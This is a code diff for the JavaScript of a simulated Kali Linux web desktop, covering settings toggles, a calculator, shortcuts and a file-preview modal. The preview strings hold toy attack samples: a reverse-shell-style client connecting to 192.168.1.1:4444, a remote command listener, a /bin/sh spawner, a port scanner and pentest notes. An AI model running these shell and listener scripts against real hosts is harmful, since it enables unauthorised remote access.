+// 设置开关 — 点击直接生效
+function toggleSet(key, el) {
+  SETTINGS[key] = !SETTINGS[key];
+  el.classList.toggle('on', SETTINGS[key]);
+  applySettings(); saveSettings();
+
+  // 即时更新描述文字
+  var descs = {
+    darkMode: SETTINGS.darkMode ? '☀️→🌙 已切换为深色主题' : '🌙→☀️ 已切换为浅色主题',
+    matrixRain: SETTINGS.matrixRain ? '🟢 Matrix 雨已开启' : '⚫ Matrix 雨已关闭',
+    blurEffects: SETTINGS.blurEffects ? '🟢 毛玻璃效果已开启' : '⚫ 毛玻璃效果已关闭',
+    firewall: SETTINGS.firewall ? '🛡️ 防火墙已启用 — 阻止未授权入站' : '⚠️ 防火墙已关闭 — 系统暴露',
+    vpn: SETTINGS.vpn ? '🔒 VPN 已连接 — 流量加密中' : '🔓 VPN 已断开',
+    proxy: SETTINGS.proxy ? '🌐 代理已启用 — 127.0.0.1:8080' : '⚫ 代理已关闭 — 直接连接'
+  };
+  toast(descs[key] || (key+' 已切换'));
+
+  // 更新描述区
+  var dEl = document.getElementById('d-'+key);
+  if (dEl) {
+    var txt = {
+      darkMode: SETTINGS.darkMode?'🌙 当前为深色主题':'☀️ 当前为浅色主题',
+      matrixRain: SETTINGS.matrixRain?'🟢 Matrix 雨正在运行':'⚫ Matrix 雨已停止',
+      blurEffects: SETTINGS.blurEffects?'🟢 Dock 和菜单栏使用模糊效果':'⚫ 模糊已关闭，使用纯色背景',
+      firewall: SETTINGS.firewall?'🛡️ 已启用 — 阻止未授权入站连接':'⚠️ 已关闭 — 系统暴露风险增加',
+      vpn: SETTINGS.vpn?'🔒 已连接 — 流量已加密':'🔓 未连接 — 使用真实网络',
+      proxy: SETTINGS.proxy?'🌐 已启用 — 127.0.0.1:8080 (虚拟)':'⚫ 未启用 — 直接连接'
+    };
+    dEl.textContent = txt[key] || '';
+  }
+
+  // 更新 tray 图标
+  if (key === 'vpn') {
+    var vpnI = document.getElementById('tray-vpn');
+    if (vpnI) vpnI.style.opacity = SETTINGS.vpn ? '1' : '0.3';
+  }
+}
+
+function setFont(v) {
+  SETTINGS.fontSize=parseInt(v);
+  document.documentElement.style.fontSize=v+'px';
+  var fv=document.getElementById('font-val'); if(fv) fv.textContent=v+'px';
+  saveSettings();
+}
+
+function resetAll() {
+  if(!confirm('确定恢复所有设置为默认值？')) return;
+  localStorage.removeItem(STORAGE_KEY);
+  localStorage.removeItem(HISTORY_KEY);
+  localStorage.removeItem(BOOKMARK_KEY);
+  for(var k in SETTINGS) delete SETTINGS[k];
+  loadAll();
+  if(document.getElementById('w-set')) renderSettings();
+  toast('设置已恢复默认');
+}
+
+// ============================================================
+//  文件预览
+// ============================================================
+function showFile(name) {
+  var files = {
+    'readme.txt': '欢迎使用 Kali Linux 网页桌面！\n\n这是一个完全在浏览器中运行的模拟桌面环境。\n所有工具都是真实可交互的。\n\n试试终端命令：ls, cd, cat, python...',
+    'notes.md': '# 渗透测试笔记\n\n## 信息收集\n- nmap -sV target.com\n- whatweb target.com\n- theharvester -d domain.com\n\n## 漏洞利用\n- burpsuite 拦截请求\n- sqlmap 自动化SQLi\n- metasploit 框架\n\n## 后渗透\n- 提权检查 / 持久化 / 横向移动',
+    'todo.txt': '1. apt update && apt upgrade\n2. 检查防火墙规则\n3. 扫描内网存活主机\n4. 审查SSH配置\n5. 备份重要数据',
+    'exploit.py': '#!/usr/bin/env python3\nimport socket\nHOST="192.168.1.1"; PORT=4444\ns=socket.socket(); s.connect((HOST,PORT))\nprint("[+] 已连接"); s.send(b"whoami\\n")\nprint(s.recv(1024).decode()); s.close()',
+    'scan.sh': '#!/bin/bash\n# 快速端口扫描器\ntarget=$1\nfor p in 22 80 443 3306 3389 4444 8080; do\n  timeout 1 bash -c "echo>/dev/tcp/$target/$p" 2>/dev/null && echo "$p 开放"\ndone',
+    'payload.c': '#include <stdio.h>\n#include <unistd.h>\nint main(){\n  char*c="/bin/sh"; char*a[]={c,NULL};\n  execve(c,a,NULL); return 0;\n}',
+    'hash.py': 'import hashlib,sys\nif len(sys.argv)<2:\n  print("用法: hash.py <字符串>"); sys.exit(1)\nfor a in ["md5","sha1","sha256"]:\n  h=hashlib.new(a); h.update(sys.argv[1].encode())\n  print(f"{a.upper()}: {h.hexdigest()}")',
+    'listener.py': '#!/usr/bin/env python3\nimport socket\ns=socket.socket()\ns.bind(("0.0.0.0",4444)); s.listen(1)\nc,a=s.accept(); print(f"[+] {a}")\nwhile 1:\n  cmd=input("$ ")\n  c.send(cmd.encode()+b"\\n")\n  print(c.recv(4096).decode())',
+    'projects/': '📁 projects/\n  ├── exploit.py  (Python 反向Shell)\n  ├── scan.sh     (Bash 端口扫描)\n  └── payload.c   (C Shellcode)',
+    'tools/': '📁 tools/\n  ├── hash.py       (多算法哈希)\n  └── listener.py  (监听端)'
+  };
+  var text = files[name] || '文件未找到';
+  document.getElementById('modal-title').textContent = '📄 '+name;
+  document.getElementById('modal-body').textContent = text;
+  document.getElementById('modal-overlay').classList.add('show');
+}
+function closeModal(e) {
+  if(!e || e.target===document.getElementById('modal-overlay'))
+    document.getElementById('modal-overlay').classList.remove('show');
+}
+
+// ============================================================
+//  Calculator
+// ============================================================
+var cVal='0',cPrev=null,cOp=null;
+function calcNum(n){var d=document.getElementById('calc-disp');if(!d)return;if(cVal==='0'&&n!=='.')cVal=n;else if(n==='.'&&cVal.indexOf('.')>=0)return;else cVal+=n;d.textContent=cVal;}
+function calcOp(op){cPrev=parseFloat(cVal);cOp=op;cVal='0';}
+function calcEq(){if(cPrev===null||cOp===null)return;var cur=parseFloat(cVal),res;switch(cOp){case'+':res=cPrev+cur;break;case'-':res=cPrev-cur;break;case'*':res=cPrev*cur;break;case'/':res=cur===0?'错误':cPrev/cur;break;case'%':res=cPrev%cur;break;}cVal=String(res);var d=document.getElementById('calc-disp');if(d)d.textContent=cVal;cPrev=null;cOp=null;}
+function calcClear(){cVal='0';cPrev=null;cOp=null;var d=document.getElementById('calc-disp');if(d)d.textContent='0';}
+function calcBack(){cVal=cVal.length>1?cVal.slice(0,-1):'0';var d=document.getElementById('calc-disp');if(d)d.textContent=cVal;}
+
+// ============================================================
+//  快捷键
+// ============================================================
+document.addEventListener('keydown', function(e) {
+  if(e.ctrlKey||e.metaKey){
+    var map={'1':'terminal','2':'editor','3':'files','4':'browser','5':'calculator','6':'settings'};
+    if(map[e.key]){e.preventDefault();openApp(map[e.key]);}
+  }
+  if(e.key==='Escape') closeModal();
+});
+
+// ============================================================
+//  初始化
+// ============================================================
+loadAll();
+</script>
+</body>
+</html>
